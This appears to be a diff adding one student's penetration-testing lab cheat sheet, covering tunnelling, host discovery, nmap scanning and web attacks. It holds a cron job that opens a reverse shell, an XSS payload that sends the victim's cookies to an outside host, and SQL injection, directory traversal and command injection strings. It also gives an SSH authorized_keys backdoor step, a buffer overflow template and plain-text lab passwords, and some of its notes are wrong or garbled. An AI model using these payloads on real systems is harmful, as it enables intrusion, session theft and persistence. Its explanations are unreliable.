@@ -1,0 +1,221 @@
+==========
+WEB SITES
+==========
+https://www.w3schools.com/xml/xpath_syntax.asp
+https://www.exploit-db.com
+Google dork website https://www.exploit-db.com/google-hacking-database
+Wiki site https://en.wikipedia.org/wiki/Google_hacking
+
+Jump: 10.50.13.222
+Pass:passwordz
+
+Notes: http://10.50.15.101:8080
+=====================
+Important Commands
+=====================
+proxychains scp -P 22 comrade@localhost:/tmp/test_file2.txt .
+-Securely copies test_file2.txt from the local /tmp directory to the current directory through a proxy on port 22.
+
+/usr/sbin/john test_file2.txt -wordlist="test_file1.txt"
+-Uses John the Ripper to crack passwords in test_file2.txt using test_file1.txt as the wordlist. 
+
+* * * * * * /bin/bash -c 'bash -i >& /dev/tcp/192.168.28.135/33403 0>&1
+-A cron job that spawns a reverse shell to 192.168.28.135 on port 33403 every minute.
+
+proxychains xfreerdp /v:192.168.28.5 /u:comrade /p:StudentPrivPassword +clipboard
+-Connects to an RDP session at 192.168.28.5 using given creds through a proxy with clipboard sharing enabled.
+- change size if you want size:1900x1000 before +clipboard
+python3 -m http.server 8000
+-Starts a simple HTTP server on port 6000 to serve files from a current directory.
+
+If you see Javascript, through f12 you can manually call those functions via the console.
+10.50.137.17
+
+=====================
+Tunneling
+=====================
+ssh student@10.50.13.222 -D 9050
+
+ssh student@10.50.13.222 -L 2201:192.168.28.105:2222
+
+ssh comrade@localhost -p 2201 -L 2202:192.168.28.5:3389
+
+ssh comrade@localhost -p 2202 -D 9050
+
+=====================
+Methodology
+=====================
+host discovery
+host enum ( port scanning )
+host interr ( banner grabbing )
+
+Web servers
+--script http-enum
+interact with the website normally
+view page source
+
+=====================
+Scrapping with Python
+=====================
+(Install if needed)
+apt install python3-pip
+pip3 install lxml
+pip3 install requests
+--------------------------
+
+import lxml.html
+import requests
+
+page = requests.get('http://quotes.toscrape.com')
+tree = lxml.html.fromstring(page.content)
+
+authors = tree.xpath('//small[@class="author"]/text()')
+
+print ('Authors: ',authors)
+
+
+==============
+HOST DISCOVERY
+==============
+for i in {2..254} ;do (ping -c 1 192.168.28.$i | grep "bytes from" &) ;done
+for i in {1..254} ;do (ping -c 1 192.168.28.$i | grep "bytes from" &) ;done | awk '{ print $4 }' | sed 's/://g'
+
+
+Can help Identify a box based on the ping response
+128 = windows
+64 = some type of nix
+60 = mac
+255 = solaris
+
+-------------------------------
+
+Port enum
+proxychains nmap -sT -Pn -iL ips --open
+proxychains nmap -sT -Pn -iL ips -p 1-5000 --open
+proxychains nmap -sT -Pn 192.168.28.120 --open
+proxychains nmap -sT -Pn 192.168.28.111 -p 80 --script http-enum
+proxychains nmap -sT -Pn 192.168.28.111 -p 445 --script smb-os-discovery
+
+
+----------------------------------
+==============
+HOST INTERROGATION
+==============
+http-enum script
+robots.txt
+view page / interact normally
+view source
+
+
+python3 -m http.server 4000
+=====================
+Nmap Scripts location
+=====================
+
+Located in /usr/share/nmap/scripts
+
+Ls -la . | grep "smb*"  ( show all possible smb scripts)
+
+===========
+Helpful Tips
+===========
+proxychains xfreerdp /u:comrade /p:StudentMidwayPassword /v:192.168.28.120
+- If you see port 3389 (RDP), then you use the free rdp command to get a gui on a windows system.
+
+
+If you are on a website and you see a login page thats a sign of  SQL Injection Ford' OR 1='1 .
+
+
+T1 only
+
+
+Offset 76
+
+
+
+code?
+#!usr/bin/python
+
+buffer = '\x41' * ###
+
+EIP = '\xXX\xXX\xXX\xXX'
+
+NP = '\x90' * 10
+
+buf = "SHELLCODE"
+uuuuuuuuuuuuuuuuuuuuuuuu
+
+
+code if your buffer is 62
+#!usr/bin/python
+
+buffer = '\x41' * 62
+
+EIP = '\xXX\xXX\xXX\xXX'
+
+NP = '\x90' * 10
+
+buf = "SHELLCODE"
+
+===========
+Confusing Notes
+===========
+
+Run this in a location without validation.
+<script>alert("hacked")</script>
+
+<script>document.location="http://10.50.171.77:8000/whatever.php?username=" +document.cookie;</script>
+
+Input boxes
+
+Directory Traversal
+../../../../../../etc/passwd
+../../../../../../etc/hosts
+192.168.28.110 WinDom
+
+/uploads folder in robot/txt means that malicious file upload is avalaible 
+
+Default web server directory is!
+/var/www/html
+
+malicous uploads (Only when you can upload)
+ls -la
+whoamI (gives you the home directory)
+cat /etc/passwd
+cat /etc/shadow
+ls -la /var/www/html
+ls -la /var/www
+echo "rsa key" >> /var/www/.ssh/authorized_keys
+
+
+/home/bobbilly
+
+
+If you can enter input
+Directory Traveral
+Command Injection
+
+ssh-keygen -t -rsa -b 4096
+click enter
+y
+enter again.
+
+cat rsa.pub file
+copy it all
+
+Cmd injection
+Test with ; 
+; ls -la
+; whoami
+; cat etc/passwd
+
+
+If asking for a system command such as ping its probably a command injection. 
+
+mkdir /var/www/ssh
+
+
+Test upload with ls- la
+
+
+
